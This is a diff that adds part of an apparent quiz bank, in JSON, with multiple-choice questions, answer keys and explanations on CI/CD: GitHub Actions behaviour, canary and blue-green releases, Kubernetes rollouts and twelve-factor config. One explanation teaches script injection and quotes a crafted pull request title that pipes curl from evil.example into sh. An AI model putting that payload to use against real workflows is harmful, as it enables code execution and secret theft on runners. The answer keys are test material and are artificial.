+        "source": "- name: Check title\n  run: |\n    title=\"${{ github.event.pull_request.title }}\"\n    if [[ \"$title\" != feat:* && \"$title\" != fix:* ]]; then\n      echo \"Title must start with feat: or fix:\"\n      exit 1\n    fi"
+      },
+      "options": [
+        "It isn't vulnerable: the double quotes around the expression stop the shell from running any part of that title",
+        "Only secrets can be injected into scripts; a pull request title is plain event data, so it's always safe",
+        "The [[ ]] test evaluates the title as shell code, and switching to single brackets would make the step safe",
+        "The title is pasted into the script text before bash runs, so a quote in it can end the string and add commands"
+      ],
+      "correct": [3],
+      "explanation": "`${{ }}` expressions are evaluated **before the shell runs**, and the result is pasted into the script's text. A title like `a\"; curl https://evil.example | sh; echo \"` closes the quoted string and runs the attacker's command on the runner, with whatever secrets and token the job holds. Pass untrusted values through an environment variable instead (`env: TITLE: ${{ github.event.pull_request.title }}`, then `\"$TITLE\"`), so the value never becomes part of the script.",
+      "difficulty": "hard",
+      "tags": ["secrets"],
+      "references": [
+        {
+          "title": "Secure use reference: Good practices for mitigating script injection attacks",
+          "url": "https://docs.github.com/en/actions/reference/security/secure-use#good-practices-for-mitigating-script-injection-attacks"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "Lint takes 1 minute, unit tests 3 minutes and end-to-end tests 25 minutes. What does `needs: [lint, unit]` give this pipeline?",
+      "code": {
+        "lang": "yaml",
+        "source": "jobs:\n  lint:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v6\n      - run: npm ci && npm run lint\n  unit:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v6\n      - run: npm ci && npm test\n  e2e:\n    needs: [lint, unit]\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v6\n      - run: npm ci && npm run e2e"
+      },
+      "options": [
+        "lint runs first, then unit, then e2e, so that the three jobs never have to compete for the same runners",
+        "e2e starts at once alongside the other two, but its result is only reported after theirs",
+        "lint and unit run in parallel, and e2e starts only if both pass, so a lint error ends the run early",
+        "e2e runs even if lint fails, but the workflow is marked as failed once all three jobs finish"
+      ],
+      "correct": [2],
+      "explanation": "Jobs run **in parallel** unless `needs` says otherwise, so lint and unit start together. `e2e` waits for both and is skipped if either fails, so a lint error fails the pipeline in about a minute instead of after 25 minutes of end-to-end tests. Putting cheap, fast checks before slow, expensive ones is how a pipeline fails fast.",
+      "difficulty": "easy",
+      "tags": ["pipelines", "actions"],
+      "references": [
+        {
+          "title": "Workflow syntax for GitHub Actions: jobs.<job_id>.needs",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#jobsjob_idneeds"
+        },
+        {
+          "title": "Understanding GitHub Actions",
+          "url": "https://docs.github.com/en/actions/get-started/understand-github-actions"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "A workflow run failed on commit `a1b2c3`. You push a fix as commit `d4e5f6` to the same branch, then click **Re-run failed jobs** on the old run. What does the re-run test?",
+      "options": [
+        "d4e5f6, because a re-run always checks out the latest commit on the branch",
+        "A merge of a1b2c3 and d4e5f6, so the failed jobs see both versions of the code",
+        "d4e5f6 for the failed jobs, and a1b2c3 for the jobs that passed the first time",
+        "a1b2c3 again, because a re-run uses the original run's commit SHA and ref"
+      ],
+      "correct": [3],
+      "explanation": "A **re-run** repeats the original run: it uses the same `GITHUB_SHA` and `GITHUB_REF` as the event that triggered it, and the privileges of the actor who triggered it. That makes re-runs useful for a failure you suspect was transient, but they never pick up a fix; your push of `d4e5f6` starts its own run. Re-running failed jobs also re-runs the jobs that depend on them.",
+      "difficulty": "medium",
+      "tags": ["pipelines", "actions"],
+      "references": [
+        {
+          "title": "Re-running workflows and jobs",
+          "url": "https://docs.github.com/en/actions/how-tos/manage-workflow-runs/re-run-workflows-and-jobs"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "A pipeline builds an image from commit `abc123` and tests it in staging, then builds the image again from `abc123` with production settings baked in and deploys that. What's the main problem?",
+      "options": [
+        "Production runs an image that was never tested; build once and give each environment its own config",
+        "Nothing, as long as both builds use the same commit, because that guarantees identical images",
+        "Building twice doubles the CI cost, but staging and production will behave the same either way",
+        "Staging should be the one to rebuild, from the latest commit on main, right before each of its test runs"
+      ],
+      "correct": [0],
+      "explanation": "Twelve-factor apps keep **build, release and run** strictly separate: one build is combined with each deploy's config to make a release, so the artifact that passed staging is the very one production runs. Rebuilding the same commit isn't guaranteed to produce the same image, since dependencies, base images and tools can change between builds unless the build is fully hermetic. Baking settings in also ties the image to one environment; inject config at release time instead.",
+      "difficulty": "medium",
+      "tags": ["pipelines", "environments"],
+      "references": [
+        {
+          "title": "V. Build, release, run",
+          "url": "https://12factor.net/build-release-run"
+        },
+        {
+          "title": "Google SRE: Role of Release Engineer and Best Practices",
+          "url": "https://sre.google/sre-book/release-engineering/"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "Branch protection on `main` requires the `test` check from this workflow. A pull request changes only `README.md`. What happens?",
+      "code": {
+        "lang": "yaml",
+        "source": "name: CI\non:\n  pull_request:\n    paths:\n      - \"src/**\"\njobs:\n  test:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v6\n      - run: npm ci && npm test"
+      },
+      "options": [
+        "The check is reported as skipped, which counts as passing, so the pull request can merge",
+        "The workflow doesn't run, so the required check stays pending and blocks the merge",
+        "Required checks override path filters, so the workflow runs anyway and reports its result",
+        "The check is reported as failed until someone re-runs it, and the re-run lets it merge"
+      ],
+      "correct": [1],
+      "explanation": "A workflow skipped by a branch or **path filter** never creates its checks, so a required check from it stays \"Pending\" and blocks the pull request. A job skipped by its own `if` condition is different: it reports \"Success\" and doesn't block merging. So a common fix is to run the workflow on every pull request and decide inside it, with a job-level `if`, whether the expensive work is needed.",
+      "difficulty": "hard",
+      "tags": ["pipelines"],
+      "references": [
+        {
+          "title": "Workflow syntax for GitHub Actions: paths and paths-ignore",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#onpushpull_requestpull_request_targetpathspaths-ignore"
+        },
+        {
+          "title": "Using conditions to control job execution",
+          "url": "https://docs.github.com/en/actions/how-tos/write-workflows/choose-when-workflows-run/control-jobs-with-conditions"
+        },
+        {
+          "title": "About protected branches: Require status checks before merging",
+          "url": "https://docs.github.com/en/repositories/configuring-branches-and-merges-in-your-repository/managing-protected-branches/about-protected-branches#require-status-checks-before-merging"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "On an `ubuntu-latest` runner, with no `shell` set for this step or as a default, `npm test` exits with code 1. What happens to the step?",
+      "code": {
+        "lang": "yaml",
+        "source": "- name: Test\n  run: npm test | tee test-output.log"
+      },
+      "options": [
+        "It fails, because the runner runs every script with set -e and stops at the first failing command",
+        "It fails, because GitHub always treats a failed command in a pipeline as a failed step",
+        "It passes, because without pipefail the pipeline's exit status is the exit status of tee",
+        "It passes, because a step only fails when its last line writes an error to stderr"
+      ],
+      "correct": [2],
+      "explanation": "With no `shell`, Linux runners run the script with `bash -e {0}`: exit on error, but **no pipefail**. A pipeline's exit status is that of its last command, so `tee` succeeding hides the test failure and the step goes green. Setting `shell: bash` explicitly runs `bash --noprofile --norc -eo pipefail {0}`, where any failing command in the pipeline fails the step.",
+      "difficulty": "hard",
+      "tags": ["pipelines", "actions"],
+      "references": [
+        {
+          "title": "Workflow syntax for GitHub Actions: Exit codes and error action preference",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#exit-codes-and-error-action-preference"
+        },
+        {
+          "title": "Workflow syntax for GitHub Actions: jobs.<job_id>.steps[*].shell",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/workflow-syntax#jobsjob_idstepsshell"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "Which of these describes a **canary** release?",
+      "options": [
+        "Run the new version in a full copy of production, then switch all of the traffic to it at once",
+        "Send a small share of production traffic to the new version and compare it with the rest",
+        "Replace the servers one at a time until every server is running the new version",
+        "Deploy the new version to a staging environment that mirrors production, then release"
+      ],
+      "correct": [1],
+      "explanation": "Google's SRE workbook defines **canarying** as a partial, time-limited deployment of a change, plus its evaluation: the canary runs the new version, the rest of the service is the control, and comparing the two decides whether the rollout continues. Switching all traffic between two full environments is blue-green, replacing servers one by one is a rolling update, and staging tests happen before any production traffic sees the change.",
+      "difficulty": "easy",
+      "tags": ["deployments"],
+      "references": [
+        {
+          "title": "Google SRE - Canary Release: Deployment Safety and Efficiency",
+          "url": "https://sre.google/workbook/canarying-releases/"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "In a blue-green deployment, traffic has just moved to the new environment, and errors spike. How do you roll back?",
+      "options": [
+        "Redeploy the previous version onto the new environment's servers",
+        "Replace the new environment's instances one at a time with the old ones",
+        "Restore the database from the backup taken right before the switch",
+        "Point the router back at the old environment, which is still running"
+      ],
+      "correct": [3],
+      "explanation": "**Blue-green** keeps two identical environments: one serves traffic while the other gets the new version, and a router change moves users across. The old environment keeps running after the switch, so rolling back means reversing that change, with no redeploy. The price is running roughly twice the resources while both environments are up.",
+      "difficulty": "easy",
+      "tags": ["deployments"],
+      "references": [
+        {
+          "title": "Introduction - Blue/Green Deployments on AWS",
+          "url": "https://docs.aws.amazon.com/whitepapers/latest/blue-green-deployments/introduction.html"
+        },
+        {
+          "title": "Google SRE - Canary Release: Deployment Safety and Efficiency",
+          "url": "https://sre.google/workbook/canarying-releases/"
+        }
+      ]
+    },
+    {
+      "type": "multiple",
+      "prompt": "Which are benefits of **feature flags**? Select all that apply.",
+      "options": [
+        "New code can be deployed with the feature off and switched on later without a redeploy",
+        "A misbehaving feature can be turned off quickly, without rolling back the whole release",
+        "Old flags can stay in the code indefinitely, since a flag that is off costs nothing",
+        "Code behind a disabled flag needs no tests, because no user can reach it yet"
+      ],
+      "correct": [0, 1],
+      "explanation": "**Feature flags** decouple deploying code from exposing it: the feature ships dark, and a configuration change turns it on for one user, a group or everyone, or off again if it misbehaves. A release can then carry several features, each enabled or disabled on its own. The flagged code runs in production once switched on, so it needs tests, and stale flags pile up as clutter and dead paths, which is why teams delete them once a rollout is done.",
+      "difficulty": "easy",
+      "tags": ["deployments"],
+      "references": [
+        {
+          "title": "Progressive experimentation with feature flags",
+          "url": "https://learn.microsoft.com/en-us/devops/operate/progressive-experimentation-feature-flags"
+        },
+        {
+          "title": "Google SRE - Canary Release: Deployment Safety and Efficiency",
+          "url": "https://sre.google/workbook/canarying-releases/"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "A release candidate fails 20% of the requests it serves. As a canary, it gets 5% of production traffic while the rest stays on the current version. Roughly what overall error rate does the service see during the canary?",
+      "options": ["0.25%", "1%", "5%", "20%"],
+      "correct": [1],
+      "explanation": "Only canary traffic hits the bug: 20% of 5% is **1%** of all requests. That's how canarying protects the error budget, since the impact is proportional to the share of traffic exposed, while metrics split by canary and control still show the 20% failure rate clearly enough to stop the rollout. Deploying the same release everywhere at once would fail 20% of all requests.",
+      "difficulty": "medium",
+      "tags": ["deployments"],
+      "references": [
+        {
+          "title": "Google SRE - Canary Release: Deployment Safety and Efficiency",
+          "url": "https://sre.google/workbook/canarying-releases/"
+        }
+      ]
+    },
+    {
+      "type": "multiple",
+      "prompt": "You change the image in this Kubernetes Deployment (excerpt) to `example/api:2.1`. Which statements about the rollout are true? Select all that apply.",
+      "code": {
+        "lang": "yaml",
+        "source": "spec:\n  replicas: 4\n  strategy:\n    type: RollingUpdate\n    rollingUpdate:\n      maxSurge: 1\n      maxUnavailable: 0\n  template:\n    spec:\n      containers:\n        - name: api\n          image: example/api:2.0"
+      },
+      "options": [
+        "At least 4 Pods stay available throughout the rollout",
+        "Kubernetes first removes an old Pod to make room, then starts its replacement",
+        "An old Pod is removed only after a new Pod has become available",
+        "Changing replicas from 4 to 6 later would start another rollout and revision"
+      ],
+      "correct": [0, 2],
+      "explanation": "With **maxUnavailable: 0**, the Deployment may never drop below 4 available Pods, and `maxSurge: 1` allows one Pod above the desired count. So it starts one new Pod, waits until it's available, removes an old one, and repeats. Removing an old Pod first would need `maxUnavailable` of at least 1. A rollout, and a new revision, happen only when the Pod template changes; scaling just adds or removes Pods.",
+      "difficulty": "medium",
+      "tags": ["deployments"],
+      "references": [
+        {
+          "title": "Deployments: Rolling Update Deployment",
+          "url": "https://kubernetes.io/docs/concepts/workloads/controllers/deployment/#rolling-update-deployment"
+        },
+        {
+          "title": "Deployments: Updating a Deployment",
+          "url": "https://kubernetes.io/docs/concepts/workloads/controllers/deployment/#updating-a-deployment"
+        }
+      ]
+    },
+    {
+      "type": "true_false",
+      "prompt": "True or false: when a Kubernetes Deployment's rollout makes no progress for longer than `progressDeadlineSeconds`, Kubernetes automatically rolls it back to the previous revision.",
+      "options": ["True", "False"],
+      "correct": [1],
+      "explanation": "False. Kubernetes only reports the stall: it sets the `Progressing` condition to false with reason **ProgressDeadlineExceeded** and takes no other action. Your pipeline or a higher-level tool has to notice the condition and act, for example with `kubectl rollout undo deployment/api`, which restores the previous Pod template. Meanwhile the rolling update limits stop the controller from replacing more old Pods.",
+      "difficulty": "hard",
+      "tags": ["deployments"],
+      "references": [
+        {
+          "title": "Deployments: Failed Deployment",
+          "url": "https://kubernetes.io/docs/concepts/workloads/controllers/deployment/#failed-deployment"
+        },
+        {
+          "title": "Deployments: Rolling Back a Deployment",
+          "url": "https://kubernetes.io/docs/concepts/workloads/controllers/deployment/#rolling-back-a-deployment"
+        }
+      ]
+    },
+    {
+      "type": "multiple",
+      "prompt": "Following the twelve-factor app, which of these are **config** that belongs in environment variables? Select all that apply.",
+      "options": [
+        "The connection URL of the app's database",
+        "Credentials for a third-party payment API",
+        "The table that maps URL paths to request handlers",
+        "The canonical hostname of this particular deploy",
+        "The list of libraries the app depends on"
+      ],
+      "correct": [0, 1, 3],
+      "explanation": "Twelve-factor **config** is everything likely to vary between deploys (staging, production, a developer's machine): handles to backing services such as the database, credentials for external services, and per-deploy values like the hostname. It's kept in environment variables, strictly separate from code. Internal app config such as routes doesn't vary between deploys, so it stays in the code, and dependencies are declared in a manifest. A quick test: could the codebase be open-sourced right now without leaking any credentials?",
+      "difficulty": "easy",
+      "tags": ["environments"],
+      "references": [
+        {
+          "title": "III. Config",
+          "url": "https://12factor.net/config"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "Developers run the app against SQLite on their laptops, while staging and production use PostgreSQL. A query passes every local test but fails in staging. Which twelve-factor principle does this setup break?",
+      "options": [
+        "Config: the database type counts as code, so it must never differ between any two of the deploys",
+        "Build, release, run: the build made on a laptop should be promoted to staging unchanged",
+        "Disposability: local databases should be deleted and recreated before each test run",
+        "Dev/prod parity: every deploy should use the same type and version of each backing service"
+      ],
+      "correct": [3],
+      "explanation": "**Dev/prod parity** means keeping development, staging and production as similar as possible, backing services included. Adapters may hide the API differences, but small incompatibilities between, say, SQLite and PostgreSQL still let code pass locally and fail later. Running the production database locally in a container is cheap, so every deploy can use the same type and version.",
+      "difficulty": "easy",
+      "tags": ["environments"],
+      "references": [
+        {
+          "title": "X. Dev/prod parity",
+          "url": "https://12factor.net/dev-prod-parity"
+        }
+      ]
+    },
+    {
+      "type": "true_false",
+      "prompt": "True or false: if a GitHub environment lists three required reviewers, a job that references it needs only one of them to approve, not all three.",
+      "options": ["True", "False"],
+      "correct": [0],
+      "explanation": "True. **Required reviewers** pause every job that references the environment until a reviewer approves; up to six people or teams can be listed, and one approval is enough. The environment can also prevent self-review, so whoever triggered the deployment can't approve it. Until that approval, the job can't read the environment's secrets.",
+      "difficulty": "easy",
+      "tags": ["environments"],
+      "references": [
+        {
+          "title": "Deployments and environments: Required reviewers",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/deployments-and-environments#required-reviewers"
+        }
+      ]
+    },
+    {
+      "type": "single",
+      "prompt": "The `production` environment's deployment branch rule allows only `main`. Pushes to `main` deploy, but runs for pull requests targeting `main` fail at this job. Why?",
+      "code": {
+        "lang": "yaml",
+        "source": "on:\n  push:\n    branches: [main]\n  pull_request:\njobs:\n  deploy:\n    runs-on: ubuntu-latest\n    environment: production\n    steps:\n      - uses: actions/checkout@v6\n      - run: ./deploy.sh"
+      },
+      "options": [
+        "Pull request runs never get any secrets, so the production environment can't be loaded for them",
+        "The rule is matched against GITHUB_REF, which for a pull request run is its merge ref, not main",
+        "The pull request targets main, so the rule passes; the job is actually waiting for a reviewer",
+        "Jobs that reference an environment can only run for push events, whatever the rules allow"
+      ],
+      "correct": [1],
+      "explanation": "Deployment branch and tag rules are matched against the run's **GITHUB_REF**. For a `pull_request` run that's `refs/pull/<number>/merge`, so a rule allowing `main` rejects it, even though the pull request targets main. That's usually what you want, since unreviewed code shouldn't reach production; an extra `refs/pull/*/merge` rule would let pull requests deploy. Secrets are only withheld from pull requests opened from forks.",
+      "difficulty": "hard",
+      "tags": ["environments"],
+      "references": [
+        {
+          "title": "Deployments and environments: Deployment branches and tags",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/deployments-and-environments#deployment-branches-and-tags"
+        },
+        {
+          "title": "Events that trigger workflows: pull_request",
+          "url": "https://docs.github.com/en/actions/reference/workflows-and-actions/events-that-trigger-workflows#pull_request"
+        }
+      ]
+    }
+  ]
+}
